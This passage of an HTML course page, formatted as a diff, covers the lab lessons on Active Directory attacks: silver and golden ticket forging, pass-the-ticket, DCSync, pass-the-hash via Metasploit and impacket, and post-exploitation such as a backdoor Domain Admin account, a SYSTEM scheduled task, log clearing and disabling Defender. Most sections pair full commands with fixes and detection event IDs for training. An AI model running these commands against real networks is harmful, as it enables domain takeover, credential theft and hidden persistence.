+  <p>From <code>/tmp/dump.txt</code>, extract the DC machine NTLM:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>grep -i '^ws08-dc\$' /tmp/dump.txt | grep -v aes | cut -d: -f4</code></pre>
+  </div>
+
+  <h4>Exploit</h4>
+  <p>Goal: a ticket for one service, forged and consumed without the KDC's knowledge. Forge with the DC machine's AES256 key (RC4 is rejected by this KDC, same as the Golden Ticket) and inspect it (the <code>faketime</code> prefix handles the lab's clock skew — see the box in <a href="#lesson-9">Lesson 9</a>):</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>faketime '2026-11-19 02:42:00' impacket-ticketer \
+    -aesKey &lt;WS08-DC$ AES256 key from the dump&gt; -domain-sid $DOMAIN_SID \
+    -domain ws08.local -spn cifs/ws08-dc.ws08.local -user-id 500 -groups 512 Administrator
+
+faketime '2026-11-19 02:42:00' impacket-describeTicket Administrator_silver.ccache</code></pre>
+  </div>
+  <p>The forge and <code>describeTicket</code> confirmation are the evidence. Expected output:</p>
+  <div class="content-card">
+    <div class="card-title">Expected output:</div>
+    <pre><code>[*] Service Name   : cifs/ws08-dc.ws08.local
+[*] Encryption type: aes256_cts_hmac_sha1 (etype 18)
+... 10-year lifetime, forged PAC ...</code></pre>
+  </div>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk: using the AES256 silver over SMB</div>
+    <p>Using this silver with <code>smbclient -k</code> fails on this KDC with <code>SMB SessionError: STATUS_MORE_PROCESSING_REQUIRED</code> (0xc0000016) — an impacket/Kerberos session-key derivation quirk against this KDC. The <strong>forge + <code>describeTicket</code> is the evidence</strong> for this lesson; note the use quirk honestly rather than expecting the C$ listing to open. (The Golden Ticket, a TGT rather than a service ticket, does not hit this quirk.)</p>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>Recall step 3 of the Kerberos dance: the service decrypts the ticket with <em>its own key</em> and trusts the PAC. That means if <em>you</em> hold the service's key, you can write the ticket yourself, and the service will never know the difference. The KDC is out of the loop entirely: no AS-REQ, no TGS-REQ, nothing for a defender to correlate. Only the service-side logon (4624 type 3) remains, with a username that may not exist.</p>
+  <p>Golden vs Silver: keep this table in your journal:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th></th><th>Golden Ticket</th><th>Silver Ticket</th></tr></thead>
+      <tbody>
+        <tr><td>Forges</td><td>a TGT (step 1)</td><td>a service ticket (step 2)</td></tr>
+        <tr><td>Signed with</td><td>the <code>krbtgt</code> key</td><td>the service account's key (here <code>WS08-DC$</code>)</td></tr>
+        <tr><td>Scope</td><td>the whole domain: any user, any service, any host</td><td><strong>one</strong> service on <strong>one</strong> host</td></tr>
+        <tr><td>KDC contact</td><td>TGS requests occur (4769) for the forged identity</td><td><strong>none</strong>, fully offline</td></tr>
+        <tr><td>Stealth</td><td>impossible ticket lifetime, odd PAC claims</td><td>near-invisible at the KDC</td></tr>
+        <tr><td>Killed by</td><td><code>krbtgt</code> double rotation</td><td>changing the service/machine account password</td></tr>
+        <tr><td>Requires</td><td>DA-level secrets (<code>krbtgt</code>)</td><td>a single service or machine hash</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>Scope drill for class: forge silvers for other SPNs (<code>ldap/ws08-dc.ws08.local</code>, <code>host/ws08-dc.ws08.local</code>, or <code>HTTP/ws08-backup.ws08.local</code> with <code>svc_backup</code>'s own hash), and feel the blast-radius differences. A silver per service is the attacker's quiet long-term residency.</p>
+
+  <h4>Fix</h4>
+  <p>Service and machine account password rotation (automatic for machine accounts at scale, gMSA for services) is the kill switch; detection relies on service-side anomalies: logons for accounts that do not exist, or 4624s with no Kerberos pedigree.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Write the golden-vs-silver comparison in your own words and answer: which would you use for a one-time data grab, which for years-long residency, and why?</p>
+
+  <div class="content-card card-green task-below" id="task-9">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 9: Silver Ticket: Forge &amp; Use</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali</code></p>
+    <p><strong>Do:</strong> Forge the <code>cifs/ws08-dc.ws08.local</code> silver from the machine hash and confirm it with <code>describeTicket</code> (the forge + describeTicket is the evidence — SMB use of the AES256 silver hits a known quirk, see the box above). Optionally forge one more SPN's silver.</p>
+    <p><strong>Submit:</strong> The Service Name + etype lines from the forged TGS (describeTicket output), and your one-paragraph golden-vs-silver comparison.</p>
+  </div>
+</section>
+
+<section id="lesson-11" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-4),#f472b6)">11</div>
+    <div><h2>Windows-Side Ticket Ops</h2><div class="lesson-meta">mimikatz kerberos::golden /ptt, Rubeus ptt, klist, pass-the-ticket from the desktop</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The same Golden Ticket, from the attacker's real position: the compromised desktop</li>
+      <li>Pass-the-ticket: injecting a forged ticket into a live logon session</li>
+      <li>What the ticket cache tells a forensic analyst</li>
+    </ul>
+  </div>
+  <p>Everything so far ran from Kali. Real post-exploitation also happens <em>on the victim's desktop</em>, inside the interactive session. This lesson forges and injects the Golden Ticket on <code>ws08-win11</code> so that every subsequent command from that desktop is authenticated as domain <code>Administrator</code>.</p>
+  <div class="info-box warning">
+    <div class="info-box-label">Run interactively (lab quirk)</div>
+    <p>Run mimikatz <strong>on the desktop</strong> (double-click / cmd). Non-interactive contexts (WinRM shells) can hang on this lab image's console subsystem. <code>C:\Tools\mimikatz.exe</code> and <code>C:\Tools\rubeus.exe</code> are pre-staged.</p>
+  </div>
+
+  <h4>Exploit</h4>
+  <p>Goal: forge the Golden Ticket <em>and</em> inject it into the current session's ticket cache in one step (pass-the-ticket). mimikatz:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>C:\Tools\mimikatz.exe "kerberos::golden /user:Administrator /domain:ws08.local /sid:S-1-5-21-308431957-3598334045-657958698 /krbtgt:194b9b8917e7cbf0cd8dbbaeafd99d5c /groups:512 /ptt" "exit"
+klist</code></pre>
+  </div>
+  <p>or Rubeus, injecting a pre-built <code>golden.kirbi</code>:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>C:\Tools\rubeus.exe ptt /ticket:C:\Tools\golden.kirbi
+klist</code></pre>
+  </div>
+  <p>Now everything this session touches is the domain Administrator, file writes included:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>dir \\ws08-dc\c$
+Set-Content \\ws08-dc\c$\golden.txt 'ws08 golden ticket proof'
+dir \\ws08-dc\c$\golden.txt</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p><code>/ptt</code> (pass-the-ticket) writes the forged ticket into the <em>current logon session's</em> memory cache. From then on, every network action in this session (<code>dir \\ws08-dc\c$</code>, <code>net user</code>, <code>schtasks</code>) presents that ticket automatically, with no tool prompts and no passwords.</p>
+  <p><code>klist</code> is your own verification, and a defender's gift: it shows the forged ticket sitting in the cache (<code>ws08.local\administrator @ KRBTGT</code>) with its tell-tale lifetime. Memory forensics and ticket dumps find exactly this. The deliberate write of <code>golden.txt</code> to the DC's C$ works both ways: proof for your report, artifact for their incident response.</p>
+
+  <h4>Fix</h4>
+  <p>Log off or <code>klist purge</code> injected sessions during cleanup; for defenders, scan live ticket caches for impossible lifetimes and unknown users: the presence of a ticket <em>is</em> the artifact.</p>
+
+  <h4>Journal checkpoint</h4>
+  <p>Paste your <code>klist</code> output and mark the forged entry. Answer: why does injecting a ticket leave more forensic evidence than using one from a file on Kali?</p>
+
+  <div class="content-card card-green task-below" id="task-10">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 10: Windows-Side: Ticket Injection</div>
+    <p class="task-file"><strong>Where:</strong> <code>ws08-win11</code> desktop (interactive)</p>
+    <p><strong>Do:</strong> Run the mimikatz golden + <code>/ptt</code> (or Rubeus <code>ptt</code>) flow, verify with <code>klist</code>, and write <code>golden.txt</code> to the DC's C$.</p>
+    <p><strong>Submit:</strong> <code>klist</code> showing the forged ticket + the <code>dir \\ws08-dc\c$\golden.txt</code> proof.</p>
+  </div>
+</section>
+
+
+        <!-- ==== FRAGMENT 4 (lessons 12-14: post-exploitation & the full chain) ==== -->
+<section id="lesson-12" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-5),#f59e0b)">12</div>
+    <div><h2>Post-Exploitation: The Threat-Actor Checklist</h2><div class="lesson-meta">T1136, T1078, T1053.005, persistence, escalation, loot, exfiltration, covering tracks</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>The objectives real operators pursue once they hold domain power, and in what order</li>
+      <li>Hands-on: backdoor account, privilege escalation, account takeover, DC persistence</li>
+      <li>The artifact each action leaves: your first full attack-vs-event map</li>
+      <li>Going further: discovery &amp; loot, data staging, C2 persistence, and why "covering tracks" backfires</li>
+    </ul>
+  </div>
+  <p>Post-exploitation follows a short, deliberate list of objectives. With a forged ticket (or the stolen DA hash) in hand, everything below runs <strong>from the foothold desktop with the ticket injected</strong> (Lesson 11), which is exactly the realistic post-exploitation position. Each action maps to an objective and leaves a specific artifact; the blue-team column is how you get caught.</p>
+
+  <h4>The threat-actor checklist</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>#</th><th>Objective</th><th>Why</th><th>In this lab</th></tr></thead>
+      <tbody>
+        <tr><td>1</td><td>Maintain access (persistence)</td><td>Survive reboots, password resets, being kicked out</td><td>9a backdoor account · 9c scheduled task</td></tr>
+        <tr><td>2</td><td>Escalate &amp; cement privilege</td><td>Ensure the foothold has every right needed, permanently</td><td>9a Domain Admins group · Lesson 13 PTH</td></tr>
+        <tr><td>3</td><td>Expand (lateral movement)</td><td>Reach more hosts, more credentials</td><td>9e DCSync-derived access · Lesson 13</td></tr>
+        <tr><td>4</td><td>Complete the objective</td><td>The actual crime: data theft, sabotage, espionage</td><td>9g discovery &amp; loot · 9i staging &amp; exfil</td></tr>
+        <tr><td>5</td><td>Degrade defense &amp; cover tracks</td><td>Buy time</td><td>9h, and its counterproductive surprises</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>9a. Create a persistent backdoor account (Account Manipulation, T1136)</h4>
+  <p>Goal: an account <em>you</em> control that outlives every password reset they make.</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>klist
+net user ws08backdoor V1g!lance2026 /add /domain
+net group "Domain Admins" ws08backdoor /add /domain
+net group "Domain Admins" /domain</code></pre>
+  </div>
+  <p>Expected: the account appears in the domain and in <code>Domain Admins</code>. A DA backdoor that <strong>survives every password reset</strong>. Only <code>krbtgt</code> rotation and account cleanup kill it. Artifacts: <strong>4720</strong> (user created) + <strong>4728/4732</strong> (added to privileged group).</p>
+
+  <h4>9b. Take over existing accounts (Valid Accounts, T1078)</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>net user svc_iis Hacked2026! /domain       # reset a service account's password
+net user student01 Pwned2026! /domain      # or a user's</code></pre>
+  </div>
+  <p>Owning accounts that monitoring already trusts is quieter than creating new ones. The demonstrated lesson: after resetting <code>svc_backup</code>, the <strong>Golden Ticket still listed the DC's C$</strong>: <em>password resets do not invalidate forged tickets; only krbtgt rotation does</em>. Artifacts: 4723/4724 (password reset attempts).</p>
+
+  <h4>9c. Persistence on the Domain Controller (Scheduled Task, T1053.005)</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>schtasks /create /s ws08-dc /tn "WindowsUpdateCheck" /tr "cmd /c echo ws08-backdoor >> C:\Windows\Temp\ws08.txt" /sc ONSTART /ru SYSTEM /f
+schtasks /query /s ws08-dc /tn "WindowsUpdateCheck"</code></pre>
+  </div>
+  <p>A SYSTEM scheduled task on the DC = code execution at every boot, forever. Note the camouflage: a name that looks like maintenance. Variants worth knowing: startup-folder drop over SMB, registry <code>Run</code> keys, service creation. Artifacts: <strong>4698</strong> (task created), especially remotely on a DC.</p>
+
+  <h4>9d. Staging payloads over the forged SMB channel</h4>
+  <p>You can stage your own action set onto the DC over the forged SMB channel. Write the batch locally, then push it across:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code># write a small action batch locally (threat-actor checklist: account + escalation + task + proof)
+cat &gt; /tmp/actor.bat &lt;&lt;'EOF'
+@echo off
+set OUT=C:\ws08-out.txt
+echo === create a persistent backdoor account === &gt; %OUT%
+net user ws08backdoor V1g!lance2026 /add /domain &gt;&gt; %OUT% 2&gt;&amp;1
+echo === escalate it to Domain Admins === &gt;&gt; %OUT%
+net group "Domain Admins" ws08backdoor /add /domain &gt;&gt; %OUT% 2&gt;&amp;1
+echo === verify Domain Admin membership === &gt;&gt; %OUT%
+net group "Domain Admins" /domain &gt;&gt; %OUT% 2&gt;&amp;1
+echo === persistence: scheduled task on the DC (SYSTEM) === &gt;&gt; %OUT%
+schtasks /create /tn WindowsUpdateCheck /tr "cmd /c echo ws08-backdoor &gt;&gt; C:\Windows\Temp\ws08.txt" /sc ONSTART /ru SYSTEM /f &gt;&gt; %OUT% 2&gt;&amp;1
+schtasks /query /tn WindowsUpdateCheck /fo LIST &gt;&gt; %OUT% 2&gt;&amp;1
+echo === done === &gt;&gt; %OUT%
+EOF
+
+# push it onto the DC's C:\ over the forged ticket
+printf 'use c$\nput /tmp/actor.bat\nexit\n' | impacket-smbclient -k -no-pass ws08-dc.ws08.local</code></pre>
+  </div>
+  <p>Run it on the DC and pull the proof file back the same way. The batch writes everything to <code>C:\ws08-out.txt</code> for retrieval.</p>
+
+  <h4>9e. DCSync-derived actions</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code># the WHOLE directory (all user + machine hashes):
+impacket-secretsdump 'ws08.local/svc_backup:trustno1!@192.168.77.53' > dump-all.txt
+# pass-the-hash with the DA hash (no Kerberos at all):
+impacket-wmiexec -hashes :8d7d16aaca4ce189e04f3155e704fafe 'ws08.local/svc_backup@ws08-dc.ws08.local'</code></pre>
+  </div>
+  <p>The same command with <code>-outputfile /tmp/ntds</code> writes the full <strong>NTDS.dit</strong> dump, the artifact students must learn to identify: <code>ntds.ntds</code> (every account's NTLM), <code>ntds.kerberos</code> (Kerberos keys, including <code>krbtgt</code> AES), <code>ntds.secrets</code> (LSA secrets), and <code>ntds.sam</code> (local SAM). The compact variant <code>-just-dc-ntlm</code> prints only the domain NTLM hashes. Learn to spot the key lines in it:</p>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>NTDS line</th><th>What it unlocks</th></tr></thead>
+      <tbody>
+        <tr><td><code>krbtgt:502:…:194b9b89…</code></td><td>Golden Ticket (Lesson 9)</td></tr>
+        <tr><td><code>WS08-DC$:1001:…</code></td><td>Silver Ticket / machine account (Lesson 10)</td></tr>
+        <tr><td><code>svc_backup:1107:…</code></td><td>the Domain Admin password that started the whole chain</td></tr>
+        <tr><td><code>Administrator:500:…</code>, <code>WS-08-WIN11$:…</code></td><td>pass-the-hash material (Lesson 13)</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p>This single command is total domain compromise: every reusable credential in the building, from one cracked service password. That is why the detection lesson hunts Event <strong>4662</strong> (replication rights) from a host that is not a domain controller.</p>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk</div>
+    <p>impacket's <code>changepasswd</code>/<code>addcomputer</code> over Kerberos hit handshake quirks on this 2025 KDC (<code>STATUS_MORE_PROCESSING_REQUIRED</code>); the native <code>net user</code> desktop path and Metasploit psexec (Lesson 13) are the reliable class routes. DCSync itself works perfectly.</p>
+  </div>
+
+  <h4>9f. Metasploit: sessions with password AND hash</h4>
+  <p>Metasploit's psexec module delivers a meterpreter session to the DC with the DA <em>password</em> and with <em>hash-only</em> auth; you can then run your staged action batch (<code>actor.bat</code> from 9d) and download the proof file. Full detail in Lesson 13.</p>
+
+  <h4>9g. Discovery &amp; loot hunting</h4>
+  <p>Real actors do not stop at access; they find what is worth stealing:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[ws08-win11 — RDP desktop / cmd]</span></div>
+    <pre><code>net view \\ws08-dc /all                       # what shares exist?
+dir \\ws08-dc\c$\Users\Administrator          # profile loot
+dir \\ws08-dc\c$\inetpub                      # web roots, configs, backups
+type \\ws08-dc\c$\Windows\Panther\unattend.xml  # unattended install files keep passwords</code></pre>
+  </div>
+  <p>What to look for wherever you land: backup archives, <code>web.config</code>/<code>appsettings.json</code> with connection strings, password files, key material, business data. Artifacts: share-access events (5140/5145) with unusual listing patterns.</p>
+
+  <h4>9h. Defense degradation &amp; covering tracks, and why it backfires</h4>
+  <ul>
+    <li><code>wevtutil cl Security</code> "clears the tracks", and writes Event <strong>1102</strong> ("the audit log was cleared"), which is <em>more</em> conspicuous than most attacks. Professionals rarely clear logs; the clearing itself is the loudest possible alarm.</li>
+    <li><code>Set-MpPreference -DisableRealtimeMonitoring $true</code>. Disabling defenses leaves registry and operational-log artifacts and screams "hands-on-keyboard attacker".</li>
+    <li>Stopping SIEM/EDR agents telegraphs the same. The honest lesson: <strong>cover-your-tracks actions are usually louder than the intrusion</strong>; quiet persistence beats loud scrubbing.</li>
+  </ul>
+
+  <h4>9i. Data staging, exfiltration &amp; C2 persistence</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">text</span></div>
+    <pre><code>stage loot  -&gt; C:\Windows\Temp\ or a share; archive with Compress-Archive
+exfiltrate  -&gt; impacket-smbclient get over the forged channel, or meterpreter download
+C2 persist  -&gt; registry Run key:  reg add ...\CurrentVersion\Run /v Updater /d "C:\Tools\update.exe"
+            -&gt; new service:      sc create ws08svc binPath= C:\Tools\update.exe
+            -&gt; scheduled task:   (9c — the class favorite: reliable, on-boot, SYSTEM)</code></pre>
+  </div>
+  <p>Each persistence primitive has a distinct artifact: registry modification (4657), service install (7045), task creation (4698). Big outbound archives leaving the network are the exfil tell.</p>
+
+  <h4>The artifact map (study this for Task 13)</h4>
+  <div class="table-wrapper">
+    <table>
+      <thead><tr><th>Action</th><th>Objective</th><th>Primary artifacts</th></tr></thead>
+      <tbody>
+        <tr><td>Kerberoasting requests</td><td>credential access</td><td>4769 (etype 0x17, one user, many SPNs)</td></tr>
+        <tr><td>DCSync</td><td>credential access</td><td>4662 replication rights from a non-DC</td></tr>
+        <tr><td>Golden Ticket use</td><td>lateral movement</td><td>4769 without preceding 4768; impossible lifetimes</td></tr>
+        <tr><td>Silver Ticket use</td><td>lateral movement</td><td>nothing at the KDC, only service-side 4624s</td></tr>
+        <tr><td>Backdoor account</td><td>persistence / escalation</td><td>4720 + 4728/4732</td></tr>
+        <tr><td>Account takeover</td><td>credential access</td><td>4723/4724</td></tr>
+        <tr><td>Scheduled task</td><td>persistence</td><td>4698 (on a DC = high fidelity)</td></tr>
+        <tr><td>Log clearing</td><td>defense evasion</td><td>1102, the alarm that announces the scrub</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h4>Journal checkpoint</h4>
+  <p>For every action you ran, write: objective, exact command, output/proof, and artifact it left. This table becomes the core of your report.</p>
+
+  <div class="content-card card-green task-below" id="task-11">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg><span style="display:inline-block;margin-left:8px;padding:1px 8px;background:var(--color-accent-green-strong);color:#052e16;font-size:0.7rem;font-weight:700;letter-spacing:0.06em;border-radius:4px;vertical-align:middle;">REQUIRED</span>TASK 11: Post-Exploitation: The Checklist</div>
+    <p class="task-file"><strong>Where:</strong> <code>ws08-win11</code> (ticket injected) or from the DC after staging your action batch</p>
+    <p><strong>Do:</strong> Complete objectives 1–2 hands-on: create <code>ws08backdoor</code>, add it to Domain Admins, verify; create the <code>WindowsUpdateCheck</code> task on the DC. Then choose one action each from objectives 4 and 5 and run it (loot hunt or staging; do <strong>not</strong> actually clear the Security log on the shared DC; demonstrate the command in your journal instead).</p>
+    <p><strong>Submit:</strong> Proof of the backdoor in Domain Admins + the DC task listing, plus your action→artifact table.</p>
+  </div>
+</section>
+
+<section id="lesson-13" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-6),#ef4444)">13</div>
+    <div><h2>psexec &amp; Pass-the-Hash</h2><div class="lesson-meta">T1550.002, Metasploit psexec, hashes as passwords, meterpreter on the DC</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Delivering a session to the DC with the DA password, and with only the DA hash</li>
+      <li>Why a dumped hash <em>is</em> a password for network authentication</li>
+      <li>The ready-made Metasploit resource files and what each line does</li>
+    </ul>
+  </div>
+
+  <h4>Probe</h4>
+  <p>You hold two kinds of credential now: a cleartext password (<code>trustno1!</code>) and dumped NT hashes. Confirm the target one more time (445 open, DC reachable) before firing service-installing exploits. psexec is loud by design: it uploads and starts a service.</p>
+
+  <h4>Exploit</h4>
+  <p>Goal: meterpreter on the DC: once with a password, once with a hash. Run these in <code>msfconsole</code> (after standing up a handler as in Lesson 4). psexec to the DC may need one retry in this nested-virt lab — the first <code>run</code> can time out ("Service start timed out, no session"); a second <code>run</code> opens the session:</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali — msfconsole]</span></div>
+    <pre><code># password-based:
+use exploit/windows/smb/psexec
+set RHOSTS 192.168.77.53
+set SMBUser Administrator
+set SMBPass LabAdmin!2025
+
+# hash-only — the DCSync dump is enough:
+set SMBUser svc_backup
+set SMBPass aad3b435b51404eeaad3b435b51404ee:8d7d16aaca4ce189e04f3155e704fafe</code></pre>
+  </div>
+  <p>Both paths work: meterpreter sessions open on the DC (<code>192.168.77.60:4444 → 192.168.77.53</code>) with password <strong>and</strong> hash-only auth.</p>
+  <p>The cleaner class route for pass-the-hash is impacket's <code>smbexec</code> — no Metasploit needed, and it opens a shell as <code>nt authority\system</code> on the DC. Note the target syntax: the user form works; the machine form <code>WS08-DC$@…</code> breaks name resolution.</p>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">[Kali]</span></div>
+    <pre><code>impacket-smbexec -hashes :8d7d16aaca4ce189e04f3155e704fafe 'ws08.local/svc_backup@192.168.77.53'</code></pre>
+  </div>
+  <div class="info-box warning">
+    <div class="info-box-label">Lab quirk: meterpreter execute</div>
+    <p>In this nested-virt setup, meterpreter's <code>execute</code>/extension loading can fail on the DC (<code>stdapi_sys_process_execute: … cannot find the file specified</code>) despite Defender being off. The sessions open fine; use the interactive <code>shell</code> command for command execution in class. Staging quirk, not technique.</p>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>psexec is a legitimate admin tool: connect to ADMIN$, drop a service binary, start it. Metasploit's module does exactly that with a payload instead. The authentication lesson is the point of this exercise: SMB/NTLM authentication <em>uses the NT hash as the credential</em>; the challenge-response is derived from it directly. And the RC4 Kerberos key <strong>is</strong> the NT hash (Lesson 2). So a hash dumped once is a reusable password for every network service that accepts NTLM, until the account's password actually changes. That is why credential dumps are treated as total compromise, and why the <code>SMBPass</code> line above is <code>LM:NTLM</code> (the LM half, <code>aad3b435…</code>, is the empty placeholder).</p>
+  <p>Contrast for the journal: the password path needs a password; the hash-only path needs only the dump. Same session, same actions. And unlike a Golden Ticket, PTH dies when the password is reset. Real credentials have real kill switches.</p>
+
+  <h4>Fix</h4>
+  <p>Disable NTLM where you can; tier admin credentials so a hash from one tier cannot reach another; LAPS-style unique local admin passwords; and rapid password rotation on any account whose hash may have been exposed.</p>
+
+  <div class="content-card card-green task-below" id="task-12">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 12: Pass-the-Hash</div>
+    <p class="task-file"><strong>Where:</strong> <code>Kali</code> (<code>msfconsole</code> psexec or <code>impacket-wmiexec -hashes</code>)</p>
+    <p><strong>Do:</strong> Open a session on the DC using only <code>svc_backup</code>'s NT hash. Note what the hash is derived from.</p>
+    <p><strong>Submit:</strong> The opened session + one sentence explaining why the NT hash is a password equivalent.</p>
+  </div>
+</section>
+
+<section id="lesson-14" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-7),#22d3ee)">14</div>
+    <div><h2>The Full Attack Chain</h2><div class="lesson-meta">chain write-up, business impact, the password-reset lesson, krbtgt double reset</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Telling the whole chain as one story: finding → evidence → impact</li>
+      <li>What a board-level impact statement sounds like</li>
+      <li>The final exercise: rotate krbtgt and watch the forged ticket die</li>
+    </ul>
+  </div>
+
+  <h4>Exploit (one workable path)</h4>
+  <div class="code-block">
+    <div class="code-block-header"><span class="code-block-lang">text</span></div>
+    <pre><code>[1] RAT on ws08-win11                     -&gt; code execution as WS08\Docker
+[2] recon: svc_backup is Domain Admin    -&gt; the flaw that makes everything possible
+[3] kerberoast 3 SPN accounts            -&gt; $krb5tgs$23$ hashes
+[4] crack with pass.txt                 -&gt; svc_backup:trustno1!  (a DA password)
+[5] DCSync as svc_backup (via win11 pivot) -&gt; krbtgt + WS08-DC$ + every hash
+[6] forge AES256 Golden Ticket (krbtgt)  -&gt; domain Administrator for 10 years
+[7] post-exploitation                    -&gt; backdoor DA account, SYSTEM task on the DC,
+                                            loot staged, undetected</code></pre>
+  </div>
+
+  <h4>Explanation</h4>
+  <p>Write the chain as a report: every hop needs finding → evidence → impact. The impact statement a board understands: <em>one service account with a weak password and unnecessary admin rights allowed an attacker to silently obtain credentials for every account in the company, impersonate any user for ten years, and plant a backdoor that survives password resets.</em></p>
+  <p>Then the two lessons that make it real:</p>
+  <ul>
+    <li><strong>Password resets are not the cure.</strong> Resetting <code>svc_backup</code>, even resetting <code>Administrator</code>, changes nothing about a forged ticket. Incident response that stops at password rotation has not evicted the attacker.</li>
+    <li><strong>The cure is krbtgt rotation, twice.</strong> The KDC keeps the previous krbtgt key valid for replication grace, so a single reset leaves old forgeries alive. Reset, wait for AD convergence (single-DC lab: ~10 minutes), reset again. That final reset is the closing exercise of the course.</li>
+  </ul>
+
+  <h4>Field notes</h4>
+  <ul>
+    <li>After the double reset, re-run the Golden Ticket use. It fails. Capture that failure; it is the most valuable screenshot in the module.</li>
+    <li>Then re-run DCSync to get fresh material and observe: the game starts over. Rotating <code>krbtgt</code> fixes the <em>ticket</em>, not the <em>DA compromise</em>; the service account must be de-privileged too (Lesson 16).</li>
+    <li>Full reset of the lab environment (restore the pristine VM disk templates) is coordinated with your instructor.</li>
+  </ul>
+
+  <div class="content-card card-green task-below" id="task-14">
+    <div class="card-title"><svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--color-accent-green-strong)"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>TASK 14: Remediation (optional extra credit)</div>
+    <p class="task-file"><strong>Where:</strong> <code>DC (as lab admin)</code> + <code>Kali</code></p>
+    <p><strong>Do:</strong> Perform the krbtgt double reset (coordinate with the instructor; shared lab!), then retry your Golden Ticket and watch it die. Optionally patch one more finding from Lesson 16 and prove your exploit fails afterwards.</p>
+    <p><strong>Submit:</strong> Evidence of the reset + the failing ticket use + before/after write-up.</p>
+  </div>
+</section>
+
+
+        <!-- ==== FRAGMENT 5 (lessons 15-17: detection, mitigations, field manual) ==== -->
+<section id="lesson-15" class="lesson">
+  <div class="lesson-header">
+    <div class="lesson-number-badge" style="background:linear-gradient(135deg,var(--lesson-1),var(--color-accent-blue-strong))">15</div>
+    <div><h2>Detection: The Blue Team View</h2><div class="lesson-meta">4769, 4662, 4698, 4720, hunting hypotheses, what each attack leaves</div></div>
+  </div>
+  <div class="info-box objectives">
+    <div class="info-box-label">In This Lesson</div>
+    <ul>
+      <li>Turning every attack of this module into a hunting hypothesis</li>
+      <li>The five event families that matter for Kerberos abuse</li>
+      <li>Writing a detection note that a SOC can actually run</li>
+    </ul>
+  </div>
+  <p>You have run every attack. Now switch chairs. Detection here is not magic; each artifact was mentioned in its lesson; this is the consolidated map. The frame that makes detection learnable: <strong>every attack leaves a claim that does not add up</strong>: an identity asserting more than it should, doing something no legitimate peer does.</p>
+
